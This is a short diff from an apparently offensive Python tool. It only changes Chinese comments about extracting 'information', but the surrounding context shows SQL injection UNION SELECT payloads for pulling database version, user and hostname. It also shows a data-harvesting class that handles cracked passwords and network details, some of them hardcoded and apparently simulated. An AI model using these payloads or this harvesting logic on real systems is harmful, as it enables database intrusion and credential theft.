@@ -795,7 +795,7 @@ class ExploitEngine:
         }
         
         try:
-            # 嘗試提取資料庫信息
+            # 嘗試提取資料庫資訊
             info_payloads = [
                 "' UNION SELECT version(), user(), database(), 4, 5--",
                 "' UNION SELECT @@version, @@hostname, user(), 4, 5--"
@@ -1080,7 +1080,7 @@ class DataHarvester:
                 harvest_results['total_data_mb'] += 5
             
             elif data_type == 'network_configuration':
-                # 提取網絡信息
+                # 提取網絡資訊
                 network_info = self.extract_network_info()
                 harvest_results['network_info'].extend(network_info)
                 harvest_results['total_data_mb'] += 2
@@ -1113,7 +1113,7 @@ class DataHarvester:
         return cracked_passwords
     
     def extract_network_info(self):
-        """提取網絡信息"""
+        """提取網絡資訊"""
         network_info = [
             {'type': 'subnet', 'value': '192.168.1.0/24'},
             {'type': 'gateway', 'value': '192.168.1.1'},
